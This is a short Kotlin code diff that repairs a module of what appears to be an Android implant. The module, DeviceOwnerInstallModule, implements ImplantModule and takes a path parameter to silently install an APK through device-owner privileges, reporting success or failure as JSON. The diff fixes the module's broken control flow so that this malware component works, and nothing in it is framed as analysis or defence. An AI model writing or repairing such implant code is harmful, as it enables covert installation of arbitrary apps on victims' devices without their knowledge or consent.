@@ -11,13 +11,14 @@ object DeviceOwnerInstallModule : ImplantModule {
     override fun execute(context: Context, params: JSONObject): JSONObject {
         return try {
             val path = params.optString("path", "").trim()
-            if (path.isEmpty())
-            val result = JSONObject().put("ok", false).put("error", "missing_path")
-        return DeviceOwnerHelper.silentInstallApk(context, path)
-    }
-            if (result is JSONObject && !result.has("ok")) result.put("ok", true)
+            if (path.isEmpty()) {
+                return JSONObject().put("ok", false).put("error", "missing_path")
+            }
+            val result = DeviceOwnerHelper.silentInstallApk(context, path)
+            if (!result.has("ok")) result.put("ok", true)
             result
         } catch (e: Exception) {
             JSONObject().put("ok", false).put("error", e.message ?: "do_install_apk_failed")
         }
     }
+}
